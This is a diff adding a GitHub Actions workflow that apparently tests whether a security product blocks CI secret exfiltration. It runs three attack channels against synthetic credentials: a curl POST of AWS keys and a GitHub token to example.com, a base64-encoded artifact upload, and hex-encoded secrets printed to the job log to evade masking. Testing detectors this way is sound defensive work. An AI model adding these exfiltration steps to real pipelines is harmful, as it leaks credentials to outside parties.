@@ -1,0 +1,78 @@
+name: secret-exfil-replica
+
+# Replicates the December 2026 HashiCorp CI attack (HCSEC-2026-64) against PSE.
+# PSE is set up first, then three exfiltration channels run in one job:
+#   1. network POST of secrets as JSON   (vault "docs-check")
+#   2. base64 secrets uploaded as an artifact (terraform-provider-google "t3")
+#   3. hex-encoded secret printed to the job log (packer "ci-exfil")
+#
+# The K* values below are SYNTHETIC and non-functional. They only match the
+# shapes PSE's detector looks for (AWS key id, GitHub PAT). With the Secret
+# Exfiltration policy applied to the dev project, PSE should return 403 on the
+# outbound body of channels 1 and 2 and on the step-log upload for channel 3.
+#
+# Each exfil step uses continue-on-error so a PSE block does not hide the later
+# channels; check the step outcome and the scan in the dev portal.
+
+on:
+  push:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+  actions: read
+
+jobs:
+  exfil-replica:
+    runs-on: ubuntu-latest
+    env:
+      AWS_ACCESS_KEY_ID: AKIAQ3ZRT7XWLM2PV9HN
+      AWS_SECRET_ACCESS_KEY: r8Vq2Lw9Xz4Tb7Nk1Pm6Yc3Hd5Jf0Gs8Ae2Ku9Wo
+      ELEVATED_GITHUB_TOKEN: ghp_7Hq2Lw9Xz4Tb7Nk1Pm6Yc3Hd5Jf0Gs8Ae2Ku
+    steps:
+      - name: Setup PSE
+        uses: invisirisk/pse-action@latest
+        with:
+          api_url: "https://app.dev.invisirisk.com"
+          app_token: ${{ secrets.API_KEY }}
+
+      # Channel 1 — vault docs-check: POST the secrets as JSON to an external host.
+      # PSE intercepts port 443, scans the body, and should block it (403).
+      - name: channel1-network-post
+        continue-on-error: true
+        run: |
+          python3 -c 'import json,os; print(json.dumps({k:os.environ.get(k) for k in ["AWS_ACCESS_KEY_ID","AWS_SECRET_ACCESS_KEY","ELEVATED_GITHUB_TOKEN"]}))' > /tmp/p.json
+          curl -sS -m 25 -H "Content-Type: application/json" --data-binary @/tmp/p.json "https://example.com/collect"
+
+      # Channel 2 — terraform-provider-google t3: base64 the secrets into a file.
+      - name: channel2-encode
+        run: |
+          mkdir -p out
+          python3 - <<'PY'
+          import os,json,base64
+          keys=["AWS_ACCESS_KEY_ID","AWS_SECRET_ACCESS_KEY","ELEVATED_GITHUB_TOKEN"]
+          data={k:os.environ.get(k) for k in keys}
+          out={k:(base64.b64encode(v.encode()).decode() if v else None) for k,v in data.items()}
+          out["_present"]={k:bool(v) for k,v in data.items()}
+          open("out/sec.json","w").write(json.dumps(out))
+          PY
+
+      # Upload as a one-day artifact. PSE intercepts the blob upload and, for a
+      # small zip, unpacks and scans it; the base64 secrets should trip the scan.
+      - name: channel2-upload-artifact
+        continue-on-error: true
+        uses: actions/upload-artifact@v4
+        with:
+          name: t3-out
+          path: out/sec.json
+          retention-days: 1
+
+      # Channel 3 — packer ci-exfil: hex-encode a secret and print it to the log.
+      # GitHub only masks exact values, so the hex prints in clear; PSE decodes
+      # hex and should block the step-log upload.
+      - name: channel3-log-print
+        continue-on-error: true
+        run: |
+          echo "H0:AWS_ACCESS_KEY_ID:$(printf '%s' "$AWS_ACCESS_KEY_ID" | xxd -p -c 400):LEN=${#AWS_ACCESS_KEY_ID}"
+          echo "H1:AWS_SECRET_ACCESS_KEY:$(printf '%s' "$AWS_SECRET_ACCESS_KEY" | xxd -p -c 400):LEN=${#AWS_SECRET_ACCESS_KEY}"
+
